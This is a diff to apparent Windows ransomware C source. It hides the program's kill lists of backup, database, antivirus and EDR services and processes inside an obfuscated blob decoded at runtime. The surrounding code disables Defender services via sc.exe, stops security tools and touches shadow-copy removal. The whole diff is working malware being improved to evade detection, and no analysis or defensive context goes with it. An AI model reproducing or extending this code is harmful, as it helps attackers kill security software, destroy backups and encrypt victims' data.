@@ -1,3 +1,4 @@
+#include "svcblob.h"
 #include <windows.h>
 #include <tlhelp32.h>
 
@@ -9,13 +10,23 @@
 #include "api.h"
 #include "sysc.h"
 
-static const CHAR* services_to_stop[] = { "vss", "sql", "svc$", "memtas", "mepocs", "sophos", "veeam", "backup", "GxVss", "GxBlr", "GxFWD", "GxCVD", "GxCIMgr", "DefWatch", "ccEvtMgr", "ccSetMgr", "SavRoam", "RTVscan", "QBFCService", "QBIDPService", "Intuit.QuickBooks.FCS", "QBCFMonitorService", "YooBackup", "YooIT", "zhudongfangyu", "sophos", "stc_raw_agent", "VSNAPVSS", "VeeamTransportSvc", "VeeamDeploymentService", "VeeamNFSSvc", "veeam", "PDVFSService", "BackupExecVSSProvider", "BackupExecAgentAccelerator", "BackupExecAgentBrowser", "BackupExecDiveciMediaService", "BackupExecJobEngine", "BackupExecManagementService", "BackupExecRPCService", "AcrSch2Svc", "AcronisAgent", "CASAD2DWebSvc", "CAARCUpdateSvc", "WinDefend", "WdNisSvc", "Sense", "wscsvc", "SecurityHealthService" };
+static CHAR _svcb[KB_NSVC*48+64]; static CHAR* _svcp[KB_NSVC]; static int _nsvc;
+#define services_to_stop _svcp
 static const CHAR* services_to_disable[] = { "WinDefend", "WdNisSvc", "Sense", "wscsvc", "SecurityHealthService" };
 static BOOL _svc_disable(const CHAR* n) { for (int i = 0; i < _countof(services_to_disable); i++) if (!lstrcmpiA(services_to_disable[i], n)) return TRUE; return FALSE; }
 static void _svc_trace(const CHAR* n) { HANDLE h = CreateFileA("C:\\kobs.txt", FILE_APPEND_DATA, FILE_SHARE_READ | FILE_SHARE_WRITE, 0, OPEN_ALWAYS, 0, 0); if (h == INVALID_HANDLE_VALUE) return; DWORD w; WriteFile(h, n, (DWORD)lstrlenA(n), &w, 0); WriteFile(h, "\r\n", 2, &w, 0); CloseHandle(h); }
 static void _svc_disable_sc(const CHAR* n) { CHAR cl[160]; lstrcpyA(cl, "sc.exe config "); lstrcatA(cl, n); lstrcatA(cl, " start= disabled"); STARTUPINFOA si; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); PROCESS_INFORMATION pi; if (CreateProcessA(0, cl, 0,0,0, CREATE_NO_WINDOW, 0,0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 8000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } }
 
-static const WCHAR* processes_to_stop[] = { L"sql.exe", L"oracle.exe", L"ocssd.exe", L"dbsnmp.exe", L"synctime.exe", L"agntsvc.exe", L"isqlplussvc.exe", L"xfssvccon.exe", L"mydesktopservice.exe", L"ocautoupds.exe", L"encsvc.exe", L"firefox.exe", L"tbirdconfig.exe", L"mydesktopqos.exe", L"ocomm.exe", L"dbeng50.exe", L"sqbcoreservice.exe", L"excel.exe", L"infopath.exe", L"msaccess.exe", L"mspub.exe", L"onenote.exe", L"outlook.exe", L"powerpnt.exe", L"steam.exe", L"thebat.exe", L"thunderbird.exe", L"visio.exe", L"winword.exe", L"wordpad.exe", L"notepad.exe", L"MsMpEng.exe", L"MpCmdRun.exe", L"NisSrv.exe", L"MpDefenderCoreService.exe", L"SecurityHealthService.exe", L"SecurityHealthSystray.exe", L"MsSense.exe", L"CSFalconService.exe", L"CSFalconUser.exe", L"SentinelAgent.exe", L"SentinelServiceHost.exe", L"SentinelStaticEngine.exe", L"SentinelHelperService.exe", L"SentinelUI.exe", L"CortexXDR.exe", L"Cytool.exe", L"cyserver.exe", L"CyOptics.exe", L"Traps.exe", L"elastic-endpoint.exe", L"elastic-agent.exe", L"winlogbeat.exe", L"filebeat.exe", L"SophosHealth.exe", L"SophosFS.exe", L"SophosFileScanner.exe", L"SAVAdminService.exe", L"SAVService.exe", L"SophosClean.exe", L"SophosMcsAgent.exe", L"SophosUI.exe", L"SSPService.exe", L"hmpalert.exe", L"TmListen.exe", L"NTRtScan.exe", L"TmCCSF.exe", L"TMBMSRV.exe", L"TmPfw.exe", L"SfCtlCom.exe", L"TMAS_OL.exe", L"tmwscsvc.exe", L"McAfeeServiceHost.exe", L"mfevtps.exe", L"mcshield.exe", L"mfeann.exe", L"McAPExe.exe", L"mfemms.exe", L"McAfeeFirewall.exe", L"masvc.exe", L"macmnsvc.exe", L"masvcmgr.exe", L"ccSvcHst.exe", L"Rtvscan.exe", L"Smc.exe", L"SmcGui.exe", L"SepMasterService.exe", L"avp.exe", L"avpui.exe", L"kavfs.exe", L"kavfsslp.exe", L"klnagent.exe", L"vsserv.exe", L"bdagent.exe", L"bdservicehost.exe", L"epsecurityservice.exe", L"epupdateservice.exe", L"xpolicymanager.exe", L"bdredline.exe", L"productagent.exe", L"bdvpnservice.exe", L"ekrn.exe", L"egui.exe", L"eraagent.exe", L"eoppmonitor.exe", L"AvastSvc.exe", L"AvastUI.exe", L"aswidsagent.exe", L"afwserv.exe", L"avgsvc.exe", L"avgui.exe", L"avgnt.exe", L"avguard.exe", L"sched.exe", L"MBAMService.exe", L"mbamtray.exe", L"mbam.exe", L"WRSA.exe", L"WRSVC.exe", L"SBAMSvc.exe", L"SBAMTray.exe", L"VipreUI.exe", L"AVKService.exe", L"avkcl.exe", L"GDscan.exe", L"GDFirewallTray.exe", L"fshoster.exe", L"fsdevcon.exe", L"fsulservice.exe", L"fsav.exe", L"cavwp.exe", L"cmdagent.exe", L"cis.exe", L"PSUAService.exe", L"cpda.exe", L"cpmon.exe", L"cptray.exe", L"FortiClient.exe", L"FortiESNAC.exe", L"FCSSched.exe", L"FortiTray.exe", L"fmon.exe", L"fcappdb.exe", L"ZSATunnel.exe", L"ZSAUpdater.exe", L"stAgent.exe", L"nsClientService.exe", L"CylanceSvc.exe", L"CylanceUI.exe", L"BBAgent.exe", L"xagt.exe", L"xagtnotif.exe", L"cb.exe", L"CarbonBlack.exe", L"RepMgr.exe", L"RepUtils.exe", L"CybereasonActiveProbe.exe", L"CynetAgent.exe", L"CynetMS.exe", L"HuntressAgent.exe", L"HuntressUpdater.exe", L"QualysAgent.exe", L"qgs.exe", L"ir_agent.exe", L"TaniumClient.exe", L"TaniumCX.exe", L"Sysmon.exe", L"Sysmon64.exe", L"Velociraptor.exe", L"osqueryd.exe", L"wazuh-agent.exe", L"ossec-agent.exe", L"splunkd.exe", L"splunk-win-host.exe", L"zabbix_agentd.exe", L"nscp.exe", L"NSClient++.exe", L"CcmExec.exe", L"IntuneManagementExtension.exe", L"sqlservr.exe", L"sqlbrowser.exe", L"sqlagent.exe", L"MsDtsSrvr.exe", L"ReportingServicesService.exe", L"mysqld.exe", L"mysqld-nt.exe", L"mariadbd.exe", L"postgres.exe", L"mongod.exe", L"redis-server.exe", L"memcached.exe", L"firebird.exe", L"tnslsnr.exe", L"store.exe", L"EdgeTransport.exe", L"wbengine.exe", L"VeeamAgent.exe", L"Veeam.EndPoint.Service.exe", L"VeeamTransport.exe", L"veeamjobman.exe", L"bpcd.exe", L"bpbkar32.exe", L"benetns.exe", L"bengine.exe", L"cascheduler.exe", L"TrueImageMonitor.exe", L"afcdpsrv.exe", L"ReflectBin.exe", L"ReflectService.exe", L"cvd.exe", L"ClMgrS.exe", L"vmms.exe", L"vmwp.exe", L"vmcompute.exe", L"VBoxSVC.exe", L"VirtualBoxVM.exe", L"prl_disp_service.exe", L"devenv.exe", L"Code.exe", L"idea64.exe", L"pycharm64.exe", L"studio64.exe", L"mstsc.exe", L"chrome.exe", L"msedge.exe", L"iexplore.exe", L"explorer.exe", L"procmon.exe", L"procmon64.exe", L"procexp.exe", L"procexp64.exe", L"autoruns.exe", L"autoruns64.exe", L"tcpview.exe", L"systeminformer.exe", L"processhacker.exe", L"wireshark.exe", L"dumpcap.exe", L"fiddler.exe", L"x64dbg.exe", L"ida64.exe", L"ida.exe", L"windbg.exe", L"cdb.exe", L"ollydbg.exe", L"dnspy.exe", L"pestudio.exe" };
+static WCHAR _procb[KB_NPROC*48+64]; static WCHAR* _procp[KB_NPROC]; static int _nproc;
+#define processes_to_stop _procp
+static int _blob_done;
+static void _blob_init(void) { if (_blob_done) return; _blob_done = 1;
+    unsigned char sa[sizeof(KB_SVC_B)+8], pa[sizeof(KB_PROC_B)+8];
+    KB_blob(sa, KB_SVC_B, sizeof(KB_SVC_B));
+    for (int i=0,p=0; i<KB_NSVC; i++) { _svcp[i]=_svcb+p; while (sa[p]) { _svcb[p]=(CHAR)sa[p]; p++; } _svcb[p]=0; p++; } _nsvc=KB_NSVC;
+    KB_blob(pa, KB_PROC_B, sizeof(KB_PROC_B));
+    MultiByteToWideChar(CP_UTF8, 0, (char*)pa, sizeof(KB_PROC_B), _procb, KB_NPROC*48+64);
+    for (int i=0,p=0; i<KB_NPROC; i++) { _procp[i]=_procb+p; while (_procb[p]) p++; p++; } _nproc=KB_NPROC; }
 
 void _load_hidden_partitions() {
     LPCWSTR driveLetters[26] = {
@@ -107,7 +118,7 @@ void _remove_shadows() {
     }
 }
 
-void _stop_services() {
+void _stop_services() { _blob_init();
     SERVICE_STATUS_PROCESS sspMain;
     SERVICE_STATUS_PROCESS sspDep;
     DWORD dwBytesNeeded;
@@ -168,7 +179,7 @@ void _stop_services() {
     }
 }
 
-void _stop_processes() {
+void _stop_processes() { _blob_init();
     HANDLE hSnapShot = CreateToolhelp32Snapshot(TH32CS_SNAPALL, 0);
     PROCESSENTRY32W pEntry;
     pEntry.dwSize = sizeof(pEntry);
